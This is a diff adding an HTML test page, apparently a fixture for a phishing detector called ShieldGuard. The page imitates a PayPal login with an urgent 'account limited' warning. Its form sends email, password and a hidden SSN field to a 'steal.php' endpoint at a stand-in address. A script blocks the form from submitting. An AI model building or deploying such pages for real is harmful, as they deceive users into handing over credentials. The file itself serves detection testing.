@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <title>Log in to PayPal — Verify Your Account</title>
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+        background: #f5f7fa;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+      }
+      .container {
+        background: white;
+        border-radius: 12px;
+        padding: 40px;
+        width: 380px;
+        box-shadow: 0 4px 24px rgba(0, 0, 0, 0.1);
+        text-align: center;
+      }
+      .logo {
+        font-size: 32px;
+        font-weight: bold;
+        color: #003087;
+        margin-bottom: 8px;
+      }
+      .logo span {
+        color: #009cde;
+      }
+      h2 {
+        font-size: 18px;
+        color: #333;
+        margin-bottom: 24px;
+      }
+      .alert-box {
+        background: #fff3cd;
+        border: 1px solid #ffc107;
+        border-radius: 8px;
+        padding: 12px;
+        margin-bottom: 20px;
+        font-size: 13px;
+        color: #856404;
+        text-align: left;
+      }
+      input {
+        width: 100%;
+        padding: 12px 16px;
+        border: 1px solid #ddd;
+        border-radius: 8px;
+        font-size: 14px;
+        margin-bottom: 12px;
+      }
+      input:focus {
+        outline: none;
+        border-color: #003087;
+      }
+      button {
+        width: 100%;
+        padding: 12px;
+        background: #003087;
+        color: white;
+        border: none;
+        border-radius: 8px;
+        font-size: 16px;
+        font-weight: 600;
+        cursor: pointer;
+      }
+      button:hover {
+        background: #002060;
+      }
+      .links {
+        margin-top: 16px;
+        font-size: 13px;
+      }
+      .links a {
+        color: #003087;
+        text-decoration: none;
+      }
+      .footer {
+        margin-top: 24px;
+        font-size: 11px;
+        color: #999;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="container">
+      <div class="logo">Pay<span>Pal</span></div>
+      <h2>Sign in to PayPal</h2>
+
+      <div class="alert-box">
+        ⚠️ <strong>Your account has been limited.</strong> Unusual activity was
+        detected on your account. Verify your identity immediately to restore
+        access. Failure to verify will result in permanent suspension within 24
+        hours.
+      </div>
+
+      <form action="http://192.168.1.100/steal.php" method="POST">
+        <input type="email" name="email" placeholder="Email address" value="" />
+        <input type="password" name="password" placeholder="Password" />
+        <input type="hidden" name="ssn" value="" />
+        <button type="submit">Log In</button>
+      </form>
+
+      <div class="links">
+        <a href="#">Having trouble logging in?</a> · <a href="#">Sign Up</a>
+      </div>
+      <div class="footer">
+        Copyright © 1999-2026 PayPal. All rights reserved.
+      </div>
+    </div>
+
+    <script>
+      // Prevent actual form submission in test
+      document.querySelector("form").addEventListener("submit", function (e) {
+        e.preventDefault();
+        alert(
+          "TEST PAGE — Form submission blocked. This is a fake page for testing ShieldGuard."
+        );
+      });
+    </script>
+  </body>
+</html>
